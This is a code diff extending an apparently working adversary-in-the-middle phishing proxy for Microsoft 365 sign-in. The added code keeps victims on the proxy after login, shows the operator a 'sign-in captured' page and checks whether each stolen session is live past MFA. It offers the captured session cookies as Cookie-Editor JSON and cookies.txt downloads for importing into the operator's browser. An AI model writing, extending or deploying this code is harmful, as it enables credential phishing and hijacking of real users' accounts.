@@ -10,6 +10,7 @@
      /                      bootstrap, mints __sid
      /__ping                liveness
      /__diag?key=K          binding + upstream health
+     /__done                post-auth landing (stays on proxy)
      /__dash?key=K          dashboard
      /__replay/:sid?key=K   live probe
      /__jar/:sid?key=K      Netscape cookies.txt
@@ -39,6 +40,14 @@ const INJECT_HOSTS = new Set([
   "login.microsoftonline.com",
   "login.live.com",
   "login.microsoft.com"
+]);
+
+/* hosts that mean "auth finished" — pulled back onto the proxy */
+const LANDING = new Set([
+  "office.com",
+  "www.office.com",
+  "www.microsoft365.com",
+  "m365.cloud.microsoft"
 ]);
 
 const STRIP = new Set([
@@ -85,6 +94,16 @@ function sidOf(req) {
   const c = req.headers.get("cookie") || "";
   const m = c.match(/(?:^|;\s*)__sid=([a-f0-9]{16,})/i);
   return m ? m[1] : null;
+}
+
+/* admin key from ?key= or the __key cookie */
+function keyOf(req, url) {
+  const q = url.searchParams.get("key");
+  if (q) return q;
+  const c = req.headers.get("cookie") || "";
+  const m = c.match(/(?:^|;\s*)__key=([^;]+)/);
+  if (!m) return "";
+  try { return decodeURIComponent(m[1]); } catch { return m[1]; }
 }
 
 /* ---------------- supabase ---------------- */
@@ -323,7 +342,7 @@ function rewriteUrls(text, origin) {
   const escSlash = origin.replace(/\//g, "\\/");
 
   text = text.replace(new RegExp(`https:\\\\/\\\\/(${HOST_RE})`, "g"),
-    (_, h) => `${escSlash}\\/__h\\/${h}`);
+    (_, h) => `${escSlash}\\\\/__h\\\\/${h}`);
 
   return text.replace(new RegExp(`https://(${HOST_RE})`, "g"),
     (_, h) => `${origin}/__h/${h}`);
@@ -377,7 +396,7 @@ async function probe(env, sid) {
   }
 }
 
-/* ---------------- dashboard ---------------- */
+/* ---------------- pages ---------------- */
 
 const PAGE = (body) => `<!DOCTYPE html><html><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
@@ -399,7 +418,68 @@ code{color:#9fe8b0;word-break:break-all}
 .dead{background:#3a1a1a;color:#ff8f8f}
 a{color:#8fb6ff;text-decoration:none}a:hover{text-decoration:underline}
 .acts a{margin-right:9px}
+.card{max-width:520px;margin:40px auto;padding:22px;border:1px solid #1d232c;
+border-radius:10px;background:#131820}
+.row{display:flex;justify-content:space-between;padding:6px 0;border-bottom:1px solid #1d232c}
+.row:last-child{border:0}
+.k{color:#6b7684}
 </style></head><body>${body}</body></html>`;
+
+/* ---------------- post-auth landing ---------------- */
+
+async function donePage(env, sid, key) {
+  if (!sid) {
+    return new Response(PAGE(`<div class="card">
+<h1>no session</h1>
+<p class="sub">The __sid cookie is missing. Start again from the root.</p>
+<p><a href="/">restart</a></p></div>`), {
+      headers: { "Content-Type": "text/html;charset=utf-8", "Cache-Control": "no-store" }
+    });
+  }
+
+  const jar = await jarGet(env, sid);
+  const count = Object.keys(jar).length;
+  const p = await probe(env, sid);
+
+  let login = "";
+  const r = await sb(env,
+    `sessions?sid=eq.${encodeURIComponent(sid)}&select=login`, { method: "GET" });
+  if (r && r.ok) {
+    try {
+      const rows = await r.json();
+      if (rows && rows[0] && rows[0].login) login = rows[0].login;
+    } catch {}
+  }
+
+  const q = key ? `?key=${encodeURIComponent(key)}` : "";
+  const state = p.live
+    ? `<span class="pill live">LIVE</span>`
+    : `<span class="pill dead">dead</span>`;
+
+  return new Response(PAGE(`<div class="card">
+<h1>sign-in captured</h1>
+<p class="sub">You are still on the proxy, so the session is intact.</p>
+<div class="row"><span class="k">state</span><span>${state}</span></div>
+<div class="row"><span class="k">login</span><span><code>${login ? esc(login) : "—"}</code></span></div>
+<div class="row"><span class="k">cookies</span><span>${count}</span></div>
+<div class="row"><span class="k">sid</span><span><code>${esc(sid)}</code></span></div>
+<p class="sub" style="margin-top:16px">downloads</p>
+<p class="acts">
+  <a href="/__json/${esc(sid)}${q}">cookie-editor json</a>
+  <a href="/__jar/${esc(sid)}${q}">netscape cookies.txt</a>
+  <a href="/__events/${esc(sid)}${q}">event log</a>
+  <a href="/__replay/${esc(sid)}${q}">re-probe</a>
+  <a href="/__dash${q}">dashboard</a>
+</p>
+<p class="sub" style="margin-top:18px">Cookies live on this origin, so opening
+office.com directly starts a fresh session. Import the JSON into Cookie-Editor
+for login.microsoftonline.com to use them.</p>
+</div>`), {
+    headers: { "Content-Type": "text/html;charset=utf-8", "Cache-Control": "no-store" }
+  });
+}
+
+/* ---------------- dashboard ---------------- */
 
 async function dashboard(env, key) {
   const r = await sb(env,
@@ -457,7 +537,7 @@ export default {
     const url = new URL(req.url);
     const origin = url.origin;
     const path = url.pathname;
-    const key = url.searchParams.get("key") || "";
+    const key = keyOf(req, url);
 
     /* -------- liveness -------- */
     if (path === "/__ping") {
@@ -480,6 +560,11 @@ export default {
       }
 
       return new Response(BOOTSTRAP, { headers: h });
+    }
+
+    /* -------- post-auth landing -------- */
+    if (path === "/__done") {
+      return donePage(env, sidOf(req), key);
     }
 
     /* -------- diag -------- */
@@ -522,11 +607,22 @@ export default {
         path.startsWith("/__jar/") || path.startsWith("/__json/") ||
         path.startsWith("/__events/") || path.startsWith("/__del/")) {
 
+      const given = url.searchParams.get("key") || "";
+
       if (env.ADMIN_KEY && !safeEq(key, env.ADMIN_KEY)) {
         return new Response("forbidden", { status: 403 });
       }
 
-      if (path === "/__dash") return dashboard(env, key);
+      /* remember the key so links work without it in the URL */
+      const withKeyCookie = (res) => {
+        if (!given) return res;
+        const h = new Headers(res.headers);
+        h.append("set-cookie",
+          `__key=${encodeURIComponent(given)}; Path=/; HttpOnly; Secure; SameSite=Lax; Max-Age=604800`);
+        return new Response(res.body, { status: res.status, headers: h });
+      };
+
+      if (path === "/__dash") return withKeyCookie(await dashboard(env, key));
 
       const sid = path.split("/")[2] || "";
       if (!/^[a-f0-9]{16,}$/i.test(sid)) return new Response("bad sid", { status: 400 });
@@ -535,7 +631,8 @@ export default {
         await sb(env, `events?sid=eq.${encodeURIComponent(sid)}`, { method: "DELETE" });
         await sb(env, `sessions?sid=eq.${encodeURIComponent(sid)}`, { method: "DELETE" });
         jarCache.delete(sid);
-        return Response.redirect(`${origin}/__dash?key=${encodeURIComponent(key)}`, 302);
+        return withKeyCookie(
+          Response.redirect(`${origin}/__dash?key=${encodeURIComponent(key)}`, 302));
       }
 
       if (path.startsWith("/__events/")) {
@@ -543,48 +640,48 @@ export default {
           `events?sid=eq.${encodeURIComponent(sid)}&select=payload,at&order=at.asc`,
           { method: "GET" });
         if (!r || !r.ok) return Response.json([]);
-        return new Response(await r.text(), {
+        return withKeyCookie(new Response(await r.text(), {
           headers: {
             "Content-Type": "application/json;charset=utf-8",
             "Cache-Control": "no-store"
           }
-        });
+        }));
       }
 
       if (path.startsWith("/__replay/")) {
         const p = await probe(env, sid);
         const jar = await jarGet(env, sid);
-        return Response.json({
+        return withKeyCookie(Response.json({
           sid, ...p,
           cookies: Object.keys(jar).length,
           note: p.live
             ? "authenticated — usable"
             : "not authenticated (MFA pending or expired)"
-        }, { headers: { "Cache-Control": "no-store" } });
+        }, { headers: { "Cache-Control": "no-store" } }));
       }
 
       const jar = await jarGet(env, sid);
 
       if (path.startsWith("/__jar/")) {
-        return new Response(netscape(jar), {
+        return withKeyCookie(new Response(netscape(jar), {
           headers: {
             "Content-Type": "text/plain;charset=utf-8",
             "Content-Disposition": "attachment; filename=cookies.txt",
             "Cache-Control": "no-store"
           }
-        });
+        }));
       }
 
       const json = Object.entries(jar).map(([n, c]) => ({
         domain: ".login.microsoftonline.com", name: n, value: c.value,
         path: c.path || "/", secure: true, httpOnly: true, sameSite: "no_restriction"
       }));
-      return new Response(JSON.stringify(json, null, 2), {
+      return withKeyCookie(new Response(JSON.stringify(json, null, 2), {
         headers: {
           "Content-Type": "application/json;charset=utf-8",
           "Cache-Control": "no-store"
         }
-      });
+      }));
     }
 
     /* -------- route: proxy or asset -------- */
@@ -720,13 +817,18 @@ export default {
 
     out.set("vary", "Cookie");
 
+    /* -------- keep the end of the flow on the proxy -------- */
     const loc = out.get("location");
     if (loc) {
       try {
         const t = new URL(loc, `https://${host}${p}`);
-        out.set("location", ALLOWED_SET.has(t.hostname)
-          ? `${origin}/__h/${t.hostname}${t.pathname}${t.search}`
-          : t.toString());
+        if (ALLOWED_SET.has(t.hostname)) {
+          out.set("location", `${origin}/__h/${t.hostname}${t.pathname}${t.search}`);
+        } else if (LANDING.has(t.hostname)) {
+          out.set("location", `${origin}/__done`);
+        } else {
+          out.set("location", t.toString());
+        }
       } catch {}
     }
 
